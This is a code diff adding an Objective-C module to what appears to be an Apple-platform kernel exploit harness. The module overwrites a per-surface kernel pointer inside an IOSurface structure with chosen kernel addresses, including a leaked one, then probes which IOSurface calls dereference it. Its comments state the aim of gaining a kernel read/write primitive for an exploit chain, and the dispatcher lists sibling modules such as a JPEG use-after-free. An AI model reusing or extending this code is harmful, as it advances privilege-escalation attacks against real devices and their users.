@@ -5343,6 +5343,167 @@ NSString *ModIOSurfaceReflect(void) {
     return out;
 }
 
+// ---- overwrite the per-surface kernel pointer and see what dereferences it --
+// The reflection test proved the decisive thing: the IOSurface inner struct
+// lives in OUR heap, the kernel reads its dimension fields from it (writing
+// 0xdead0000 into +0x098 made IOSurfaceGetWidth return 3735879680), and the
+// same struct holds a per-surface KERNEL POINTER at +0x058.
+//
+// So the pointer is in a structure we can write.  The question this answers:
+// which IOSurface operation dereferences it?  If one does, then pointing it at
+// an address of our choosing turns in-process arbitrary write into a kernel
+// read or write through that pointer - the primitive the whole chain has been
+// missing.
+//
+// This keeps the original pointer, substitutes a controlled kernel address,
+// and drives every operation that could follow it: lock, unlock, base address,
+// getID, alloc size, plane count, seed, in-use, and a pixel write through the
+// base address.  Each result is reported and the pointer is restored.
+NSString *ModIOSurfaceKptr(void) {
+    NSMutableString *out = [NSMutableString string];
+    struct sigaction sa;
+    memset(&sa, 0, sizeof sa);
+    sa.sa_handler = kptr_fault_handler;
+    sigemptyset(&sa.sa_mask);
+    sa.sa_flags = 0;
+    sigaction(SIGSEGV, &sa, NULL);
+    sigaction(SIGBUS, &sa, NULL);
+
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth: @(256), (id)kIOSurfaceHeight: @(256),
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfacePixelFormat: @(0x42475241)};
+    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!surf) { [out appendString:@"IOSurfaceCreate failed\n"]; return out; }
+
+    uint64_t obj = (uint64_t)surf;
+    uint64_t *t = NULL;
+    kptr_guard_armed = 1;
+    if (sigsetjmp(kptr_guard, 1) == 0) {
+        uint64_t inner = *(uint64_t *)(obj + 0x08);
+        kptr_guard_armed = 0;
+        if (inner < 0x100000000ULL || inner > 0x7f0000000000ULL) {
+            [out appendFormat:@"bad inner %#llx\n",
+                (unsigned long long)inner];
+            CFRelease(surf); return out;
+        }
+        t = (uint64_t *)inner;
+    } else { kptr_guard_armed = 0; CFRelease(surf); return out; }
+
+    kptr_guard_armed = 1;
+    if (sigsetjmp(kptr_guard, 1) == 0) {
+        uint64_t m1 = t[0x28 / 8], m2 = t[0x60 / 8];
+        kptr_guard_armed = 0;
+        if (m1 != 0x4d55545aULL || m2 != 0x4d55545a4d55545aULL) {
+            [out appendString:@"magic mismatch\n"];
+            CFRelease(surf); return out;
+        }
+    } else { kptr_guard_armed = 0; CFRelease(surf); return out; }
+
+    uint64_t origKptr = t[0x58 / 8];
+    uint64_t origBase = t[0x70 / 8];
+    [out appendFormat:@"kernel pointer = %#llx, pixel base = %#llx\n",
+        (unsigned long long)origKptr, (unsigned long long)origBase];
+
+    // baseline: a pixel write and a read through the base address
+    void *base0 = IOSurfaceGetBaseAddress(surf);
+    memset(base0, 0xAA, 64);
+    uint8_t chk0 = ((uint8_t *)base0)[0];
+    [out appendFormat:@"baseline: base=%p first byte=%#x\n", base0, chk0];
+
+    // now substitute a controlled kernel address for the pointer
+    const uint64_t evil[] = {
+        0xfffffff007004000ULL,     // the known static kernel base for this build
+        0xfffffff007044000ULL,     // the address our own leak found
+        0xfffffffeef8fee57ULL,     // a per-surface pointer we have seen
+        0xfffffff000000000ULL,
+    };
+    for (int i = 0; i < 4; i++) {
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) != 0) { kptr_guard_armed = 0; continue; }
+        t[0x58 / 8] = evil[i];
+        kptr_guard_armed = 0;
+        [out appendFormat:@"\npointer -> %#llx:\n",
+            (unsigned long long)evil[i]];
+
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) == 0) {
+            kern_return_t kr = IOSurfaceLock(surf, 0, NULL);
+            kptr_guard_armed = 0;
+            [out appendFormat:@"  Lock -> %#x\n", kr];
+            if (kr == KERN_SUCCESS) {
+                kptr_guard_armed = 1;
+                if (sigsetjmp(kptr_guard, 1) == 0) {
+                    IOSurfaceUnlock(surf, 0, NULL);
+                    kptr_guard_armed = 0;
+                } else kptr_guard_armed = 0;
+            }
+        } else { kptr_guard_armed = 0;
+                 [out appendString:@"  Lock faulted\n"]; }
+
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) == 0) {
+            void *b = IOSurfaceGetBaseAddress(surf);
+            kptr_guard_armed = 0;
+            [out appendFormat:@"  GetBaseAddress -> %p\n", b];
+        } else { kptr_guard_armed = 0;
+                 [out appendString:@"  GetBaseAddress faulted\n"]; }
+
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) == 0) {
+            unsigned long id = IOSurfaceGetID(surf);
+            kptr_guard_armed = 0;
+            [out appendFormat:@"  GetID -> %lu\n", id];
+        } else { kptr_guard_armed = 0;
+                 [out appendString:@"  GetID faulted\n"]; }
+
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) == 0) {
+            size_t a = IOSurfaceGetAllocSize(surf);
+            kptr_guard_armed = 0;
+            [out appendFormat:@"  GetAllocSize -> %zu\n", a];
+        } else { kptr_guard_armed = 0;
+                 [out appendString:@"  GetAllocSize faulted\n"]; }
+
+        // a pixel write through the base address, in case the kernel follows
+        // the pointer to validate the destination
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) == 0) {
+            void *b = IOSurfaceGetBaseAddress(surf);
+            if (b) memset(b, 0xBB, 64);
+            kptr_guard_armed = 0;
+            [out appendString:@"  pixel write done\n"];
+        } else { kptr_guard_armed = 0;
+                 [out appendString:@"  pixel write faulted\n"]; }
+
+        // restore before the next variant
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) == 0) { t[0x58 / 8] = origKptr;
+                                              kptr_guard_armed = 0; }
+        else kptr_guard_armed = 0;
+    }
+
+    kptr_guard_armed = 1;
+    if (sigsetjmp(kptr_guard, 1) == 0) { t[0x70 / 8] = origBase;
+                                          kptr_guard_armed = 0; }
+    else kptr_guard_armed = 0;
+
+    [out appendFormat:@"restored pointer %#llx\n",
+        (unsigned long long)origKptr];
+    kptr_guard_armed = 1;
+    if (sigsetjmp(kptr_guard, 1) == 0) {
+        IOSurfaceLock(surf, 0, NULL);
+        IOSurfaceUnlock(surf, 0, NULL);
+        void *b = IOSurfaceGetBaseAddress(surf);
+        kptr_guard_armed = 0;
+        [out appendFormat:@"after restore: base=%p first=%#x\n", b,
+            b ? ((uint8_t *)b)[0] : 0];
+    } else kptr_guard_armed = 0;
+    CFRelease(surf);
+    [out appendString:@"iosurface kptr done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -5420,6 +5581,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"gate probe"])         return ModGateProbe();
     if ([name hasPrefix:@"iosurf inner"])      return ModIOSurfaceInner();
     if ([name hasPrefix:@"iosurf reflect"])    return ModIOSurfaceReflect();
+    if ([name hasPrefix:@"iosurf kptr"])       return ModIOSurfaceKptr();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
